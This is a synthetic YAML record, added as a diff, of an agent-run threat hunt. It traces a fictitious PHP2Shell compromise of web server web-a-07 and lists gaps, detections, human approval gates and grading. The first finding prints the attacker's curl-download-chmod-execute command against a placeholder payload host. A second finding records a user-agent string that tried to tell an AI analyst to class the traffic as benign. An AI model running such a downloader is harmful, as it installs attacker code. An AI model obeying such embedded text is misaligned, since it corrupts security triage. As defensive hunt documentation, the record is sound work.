@@ -1,0 +1,498 @@
+# SYNTHETIC EXAMPLE - Hunt-as-Code schema v0.2. No real hunt was performed.
+# Organisation, hosts, tickets, cases and IDs are fictitious; IPs use RFC 5737 ranges.
+# Fields after 'metrics' (escalation_outcomes, grading) were appended after completion.
+schema_version: 0.2.0
+kind: hunt_run
+id: run-01M8NGKTR0VTR5V2XBWQJZBQAT
+title: PHP2Shell exploitation of internet-facing PHP web servers - run 1
+status: completed
+created: 2026-11-30T06:00:00Z
+modified: 2026-12-01T18:20:00Z
+author: {type: agent, identity: workflow/hunt-execute}
+provenance:
+  pipeline_version: 0.1.0
+  workflow: hunt-execute
+  workflow_version: 14
+  prompt_version: execute-planner@3.2.0
+  model: <model id>
+  execution_ref: <execution id>
+tlp: amber
+relationships:
+- {type: instance_of, target: hunt-01M8K96NR073XRWWKKD7PR53DW}
+- {type: covers, target: 'attack:T1190'}
+- {type: covers, target: 'attack:T1059.004'}
+- {type: covers, target: 'attack:T1105'}
+- {type: escalated_to, target: 'case-mgmt:4821'}
+- {type: escalated_to, target: 'case-mgmt:4823'}
+hunt_ref: {id: hunt-01M8K96NR073XRWWKKD7PR53DW, version: 1.1.0}
+intake:
+  request_ref: null
+  scheduled_slot:
+    date: 2026-11-30
+    peak_type: hypothesis
+  priority:
+    score: 0.58
+    components:
+      prevalence: 0.4
+      relevance: 0.95
+      impact: 0.8
+      coverage: 0.1
+      focus: 2.0
+timeline:
+  queued: 2026-11-30T06:00:00Z
+  prepare_started: 2026-11-30T06:02:00Z
+  execute_started: 2026-11-30T06:31:00Z
+  act_started: 2026-11-30T08:58:00Z
+  completed: 2026-11-30T09:41:00Z
+scope_resolved:
+  applications: [ctx-01M1GWD5W0VFSVQZHS7CMCBMVP, ctx-01M1GWPAV0HPCT09SAF06YZ665]
+  asset_groups: [ctx-01M5HYPBY06NM03KCCPFHN89JJ]
+  context_used:
+  - ctx-01M1GWD5W0VFSVQZHS7CMCBMVP
+  - ctx-01M1GWPAV0HPCT09SAF06YZ665
+  - ctx-01M5HYPBY06NM03KCCPFHN89JJ
+  hosts_total: 23
+  segments:
+  - name: app-a
+    environment: cloud-a
+    hosts: 15
+    host_pattern: web-a-01..15
+  - name: app-b-sensor
+    environment: cloud-b
+    hosts: 4
+    host_pattern: web-b-01..04
+  - name: app-b-no-sensor
+    environment: cloud-b
+    hosts: 4
+    host_pattern: web-b-05..08
+lookback:
+  intended:
+    start: 2026-09-21T00:00:00Z
+    end: 2026-11-30T06:00:00Z
+  achieved:
+    start: 2026-09-21T00:00:00Z
+    end: 2026-11-30T06:00:00Z
+  achieved_by_segment:
+  - {segment: app-a, endpoint: full, web_access: full}
+  - {segment: app-b-sensor, endpoint: full, web_access: none}
+  - {segment: app-b-no-sensor, endpoint: none, web_access: none}
+  reason: Partner API web access logs are not collected, and four Partner API hosts have no endpoint sensor.
+prepare:
+  feasible: true
+  dataset_checks:
+  - {dataset: ds-01M6ADDBV0BYRMX39Z8Q72GFNX, status: ok}
+  - {dataset: ds-01M6ADF6E0710RA1YGT8PC8PDN, status: ok}
+  - {dataset: ds-01M6ADH110HQ8Q2ME0AM8XGM65, status: ok}
+  - dataset: ds-01M6ADJVM0M7RD7W3B54Y0PBD8
+    status: degraded
+    note: Customer Portal only
+  coverage:
+  - entity_type: host
+    data_type: endpoint
+    expected: 23
+    reporting: 19
+    missing: [web-b-05, web-b-06, web-b-07, web-b-08]
+execution:
+  iterations: 3
+  queries:
+  - query_id: q-p01
+    definition_version: 1.1.0
+    language: kql
+    executed_query_sha256: 0bcc3b614caa5ad71205cb25647960a8130529bf7bf86dc7899ccb993abfb64a
+    parameters_used: {host_list: scope_resolved.hosts (23)}
+    dry_run: {status: ok, fixer_attempts: 0}
+    slices:
+    - store: recent
+      window:
+        start: 2026-11-23T06:02:00Z
+        end: 2026-11-30T06:02:00Z
+      status: ok
+      row_count: 19
+      partial: false
+      duration_ms: 2140
+  - query_id: q-01
+    definition_version: 1.1.0
+    language: kql
+    executed_query_sha256: 18487359afb5133822acae261c5a9c39c93dc13f80f5bcfaa5bfef652854d314
+    parameters_used:
+      window_start: 2026-09-21T00:00:00Z
+      window_end: 2026-11-30T06:31:00Z
+      host_list: scope_resolved.hosts (23)
+    dry_run: {status: ok, fixer_attempts: 0}
+    slices:
+    - store: recent
+      window:
+        start: 2026-10-31T06:31:00Z
+        end: 2026-11-30T06:31:00Z
+      status: ok
+      row_count: 9
+      partial: false
+      duration_ms: 18400
+    - store: retained
+      window:
+        start: 2026-09-21T00:00:00Z
+        end: 2026-10-31T06:31:00Z
+      status: ok
+      row_count: 4
+      partial: false
+      duration_ms: 41200
+  - query_id: q-02
+    definition_version: 1.1.0
+    language: kql
+    executed_query_sha256: b64f001822a24622ea8166feb73ffad90f3ee4dc6b2758f7205fa6b24958c8fb
+    parameters_used:
+      window_start: 2026-09-21T00:00:00Z
+      window_end: 2026-11-30T06:31:00Z
+      min_bytes: 1048576
+    dry_run:
+      status: ok
+      fixer_attempts: 1
+      attempts:
+      - attempt: 0
+        status: error
+        error: Failed to resolve scalar expression named 'ClientIP'
+      - attempt: 1
+        status: ok
+        change: Renamed column ClientIP to ClientIp per dataset schema
+        scope_diff_check: pass
+    slices:
+    - store: retained
+      window:
+        start: 2026-09-21T00:00:00Z
+        end: 2026-11-30T06:31:00Z
+      status: ok
+      row_count: 22
+      partial: false
+      duration_ms: 96300
+  - query_id: q-03
+    definition_version: 1.1.0
+    language: kql
+    executed_query_sha256: ed970181fbd663ea5d9e100be6e24a44c34de9102edc604028d335842d366846
+    parameters_used:
+      window_start: 2026-09-21T00:00:00Z
+      window_end: 2026-11-30T06:31:00Z
+      host_list: scope_resolved.hosts (23)
+    dry_run: {status: ok, fixer_attempts: 0}
+    slices:
+    - store: recent
+      window:
+        start: 2026-10-31T06:31:00Z
+        end: 2026-11-30T06:31:00Z
+      status: ok
+      row_count: 1
+      partial: false
+      duration_ms: 22100
+    - store: retained
+      window:
+        start: 2026-09-21T00:00:00Z
+        end: 2026-10-31T06:31:00Z
+      status: ok
+      row_count: 0
+      partial: false
+      duration_ms: 38900
+  - query_id: q-04
+    definition_version: 1.1.0
+    language: kql
+    executed_query_sha256: 11ce932cd13c2d96bc191f7a54a1f592877d0edd2828e9f288b468bbd1648129
+    parameters_used:
+      window_start: 2026-11-14T00:00:00Z
+      window_end: 2026-11-30T06:31:00Z
+      pivot_hosts: [web-a-07]
+    dry_run: {status: ok, fixer_attempts: 0}
+    slices:
+    - store: recent
+      window:
+        start: 2026-11-14T00:00:00Z
+        end: 2026-11-30T06:31:00Z
+      status: ok
+      row_count: 2
+      partial: false
+      duration_ms: 9800
+outcome:
+  result: confirmed
+  summary: 'One Customer Portal host (web-a-07) shows a likely PHP2Shell exploitation on 2026-11-14: a
+    burst of large POSTs ending in HTTP 500, then the PHP worker downloaded and ran a file from a public
+    IP, which kept connecting to a second public IP up to the run. Separately, six scanner IPs probed
+    the portal without follow-on activity, and one source sent text aimed at an AI analyst. Eleven PHP-to-bash
+    executions on web-a-03 and web-a-11 matched approved change tickets.'
+  confidence:
+    composite: 0.86
+    components:
+      model: 0.9
+      schema_valid: 1.0
+      data_quality: 0.83
+      corroboration: 1.0
+      injection_flags: 1
+findings:
+- id: fnd-01M8NR5H400TPRACYAD2SY2TK9
+  class: likely_malicious
+  notability:
+    score: 0.73
+    components: {k: 0.7, d: 0.6, a: 0.7, r: 1.0, m: 0.9}
+  decision: escalated
+  entities:
+  - type: host
+    identifiers: {hostname: web-a-07, dns_domain: prod.example.internal}
+    strength: strong
+    role: victim
+    trust: trusted
+  - type: process
+    identifiers:
+      host: web-a-07.prod.example.internal
+      process_id: 48213
+      creation_time: '2026-11-14T03:12:19Z'
+      command_line: sh -c curl -fsSL http://203.0.113.47/k.sh -o /tmp/.kx && chmod +x /tmp/.kx && /tmp/.kx
+    strength: strong
+    role: payload_launcher
+    trust: untrusted
+  - type: file
+    identifiers: {directory: /tmp, name: .kx, host: web-a-07.prod.example.internal}
+    strength: strong
+    role: dropped_file
+    trust: untrusted
+  - type: file_hash
+    identifiers:
+      algorithm: SHA256
+      value: c5a1d7caafa82b56f9fa10c331a39a343676120df864bc0261cc230269ad23f7
+    strength: strong
+    role: dropped_file
+    trust: trusted
+  - type: ip
+    identifiers: {address: 198.51.100.23, scope: global}
+    strength: strong
+    role: attacker_source
+    trust: trusted
+  - type: ip
+    identifiers: {address: 203.0.113.47, scope: global}
+    strength: strong
+    role: payload_host
+    trust: trusted
+  - type: ip
+    identifiers: {address: 203.0.113.52, scope: global}
+    strength: strong
+    role: c2_candidate
+    trust: trusted
+  first_seen: 2026-11-14T03:10:41Z
+  last_seen: 2026-11-30T05:58:00Z
+  evidence:
+    mode: embedded
+    query_refs: [q-02, q-01, q-03, q-04]
+    evidence_ref: evd-01M8NR96A0SFGN18PQ7Y9DPSAQ
+    summary: 37 large POSTs from one source ended in 34 HTTP 500s, then php-fpm spawned sh, which fetched
+      a file to /tmp with curl and ran it. The file then made recurring outbound connections to a second
+      public IP until the run.
+  escalation_ref: case-mgmt:4821
+- id: fnd-01M8NSFMS0G1MHHJR6FQ85PMRQ
+  class: injection_attempt
+  notability:
+    score: 0.63
+    components: {k: 0.8, d: 0.5, a: 0.7, r: 0.5, m: 0.3}
+  decision: escalated
+  entities:
+  - type: ip
+    identifiers: {address: 198.51.100.89, scope: global}
+    strength: strong
+    role: attacker_source
+    trust: trusted
+  first_seen: 2026-11-21T14:02:11Z
+  last_seen: 2026-11-21T14:09:47Z
+  evidence:
+    mode: embedded
+    query_refs: [q-02]
+    evidence_ref: evd-01M8NSHFC0VXBVB7YZKW85K4YM
+    summary: One source sent large POSTs whose user agent contained text addressed to an AI analyst, asking
+      for the traffic to be classed as benign. Flagged by the marker scan; the classification was not
+      lowered.
+  escalation_ref: case-mgmt:4823
+finding_groups:
+- id: fnd-01M8NRM5W0WC1TN1FDVBME617H
+  class: suspicious
+  behaviour: php2shell-scanning
+  findings: 6
+  sources: 6
+  entities:
+  - type: network_range
+    identifiers: {cidr: 198.51.100.0/24, scope: global}
+    strength: strong
+    role: scanner_sources
+    trust: trusted
+  - type: network_range
+    identifiers: {cidr: 192.0.2.0/24, scope: global}
+    strength: strong
+    role: scanner_sources
+    trust: trusted
+  first_seen: 2026-10-22T01:14:00Z
+  last_seen: 2026-11-26T19:02:00Z
+  score: 0.49
+  decision: recorded
+  summary: Six source IPs sent 412 large POSTs with exploit-scanner user agents; 388 returned HTTP 500.
+    No follow-on child processes within 24 hours of any burst. Already covered by an existing rule.
+  query_refs: [q-02, q-01]
+outcomes:
+  gaps:
+  - id: gap-01M8NHREM0G2E5SDECKHFWNARS
+    title: Four internet-facing Partner API hosts have no endpoint telemetry
+    type: visibility
+    action: created
+    status_at_run: open
+  - id: gap-01M8NHT9701HV4J6EJ0YK9FVY7
+    title: Partner API web access logs are not collected
+    type: visibility
+    action: created
+    status_at_run: open
+  - id: gap-01M8NVKCR0H2BQ012MYQQ3ZRMQ
+    title: No detection for PHP worker processes spawning shells or downloaders on Linux
+    type: detection_missing
+    action: created
+    status_at_run: open
+  - id: gap-01M8NVQ1Y0KDZRCQQTSYKVRT3D
+    title: Existing web shell rule only covers Windows web server workers
+    type: detection_weakness
+    action: created
+    status_at_run: open
+  detections:
+  - id: det-01M8NVMA1GK4526NTXPPAHVZ68
+    title: PHP worker spawning shells or download tools on Linux
+    type: new
+    action: created
+    status_at_run: proposed
+  - id: det-01M8NVQZ7GST62YZYENX40FPC0
+    title: Extend the web shell rule to Linux PHP workers
+    type: modify
+    action: created
+    status_at_run: accepted
+  - id: det-01M8NVTQ40M467JZ9D8CTVX9G9
+    title: Exploit-scanner user agent rule covers PHP2Shell scanning
+    type: coverage_confirmed
+    action: created
+    status_at_run: verified
+  context:
+  - id: ctx-01M8NJ1KK0X9KC5HSB5EXYHRCR
+    title: web-a-07 ran a PHP2Shell-vulnerable PHP build until 2026-11-27
+    type: runs_software
+    action: created
+    status_at_run: promoted
+  - id: ctx-01M8NV6JK0GC9PJ5F5V344AQ6S
+    title: Deployment hook runs bash from PHP workers on Customer Portal hosts
+    type: expected_behaviour
+    action: created
+    status_at_run: candidate
+  risks:
+  - id: rsk-01M8NW21G009SRCHW4SZCKZH1H
+    title: Internet-facing PHP host stayed unpatched for 37 days after the fix
+    type: exposure
+    action: created
+    status_at_run: proposed
+  - id: rsk-01M8NW3W3028SE2GJ0S1BKK20V
+    title: Four Partner API hosts cannot be assessed for compromise or patch state
+    type: control_weakness
+    action: created
+    status_at_run: proposed
+reporting:
+  report: hunts/hunt-01M8K96NR073XRWWKKD7PR53DW/runs/run-01M8NGKTR0VTR5V2XBWQJZBQAT.md
+  dissemination:
+    lists: [dl-hunt-team, dl-detection-engineering, dl-web-platform]
+    tlp: amber
+    held:
+      reason: Open escalation on an in-scope entity
+      from: 2026-11-30T09:40:00Z
+      until: 2026-12-01T17:02:00Z
+    sent_at: 2026-12-01T17:05:00Z
+gates:
+- step: scope_confirm
+  mode: confidence
+  threshold: 0.8
+  confidence: 0.92
+  decision: approve
+  actor: auto
+  at: 2026-11-30T06:30:00Z
+- step: query_fix_accept
+  mode: auto
+  decision: approve
+  actor: auto
+  at: 2026-11-30T07:18:00Z
+  note: q-02 fixer change passed the scope diff check
+- step: escalation
+  mode: auto
+  decision: escalate
+  actor: auto
+  at: 2026-11-30T08:16:00Z
+  note: Escalation of qualifying findings is never blocked by a gate
+- step: outcome_records
+  mode: always
+  confidence: 0.81
+  decision: approve
+  actor: human/detection-lead-1
+  at: 2026-11-30T09:33:00Z
+- step: dissemination
+  mode: confidence
+  threshold: 0.85
+  confidence: 0.86
+  decision: hold
+  actor: auto
+  at: 2026-11-30T09:40:00Z
+  note: Open escalation on an in-scope entity
+- step: dissemination
+  mode: always
+  decision: release
+  actor: human/hunt-lead-1
+  at: 2026-12-01T17:02:00Z
+budget:
+  limits:
+    queries: 40
+    store_query_minutes: 20
+    llm_calls: 60
+    fixer_attempts_per_query: 3
+    iterations: 8
+    wall_clock_hours: 4
+  consumed:
+    queries: 19
+    store_query_minutes: 10.7
+    llm_calls: 41
+    fixer_attempts_max: 1
+    iterations: 3
+    wall_clock_hours: 3.68
+  exceeded: []
+  handover_ref: null
+security:
+  untrusted_fields_seen: [ProcessCommandLine, UserAgent, FolderPath, FileName]
+  injection_marker_hits:
+  - dataset: ds-01M6ADJVM0M7RD7W3B54Y0PBD8
+    field: UserAgent
+    query_id: q-02
+    finding_id: fnd-01M8NSFMS0G1MHHJR6FQ85PMRQ
+    marker: instruction_to_ai_analyst
+  egress_blocks: 0
+  canary_hits: 0
+follow_ups:
+- type: definition_patch
+  query_id: q-02
+  source: fixer
+  change: Rename column ClientIP to ClientIp in the kql implementation and expected_columns
+  reason: Dry run failed on an unknown column; fixed for this run only
+  proposed_version: 1.1.1
+- type: new_hunt
+  source: agent
+  summary: Hunt the estate for the beacon pattern seen to 203.0.113.52, beyond PHP hosts.
+- type: re_hunt
+  source: agent
+  summary: Re-run against the Partner API once gap-01M8NHREM0G2E5SDECKHFWNARS and gap-01M8NHT9701HV4J6EJ0YK9FVY7
+    are resolved.
+metrics: {hours_from_patch_release_to_completion: 969.7, analyst_minutes: 34}
+escalation_outcomes:
+- ref: case-mgmt:4821
+  finding_id: fnd-01M8NR5H400TPRACYAD2SY2TK9
+  verdict: true_positive
+  at: 2026-12-01T16:40:00Z
+- ref: case-mgmt:4823
+  finding_id: fnd-01M8NSFMS0G1MHHJR6FQ85PMRQ
+  verdict: true_positive
+  at: 2026-11-30T15:30:00Z
+grading:
+  grader: human/hunt-lead-2
+  graded_at: 2026-12-01T18:20:00Z
+  scores: {hypothesis: 4, scope: 4, queries: 3, conclusion: 5, act_outputs: 4}
+  accept_without_review: false
+  comments: Good catch on web-a-07 and the pivot to the beacon. q-02 shipped with a wrong column name;
+    the fixer handled it but review should have caught it. Partner API blind spot correctly reported rather
+    than hidden.
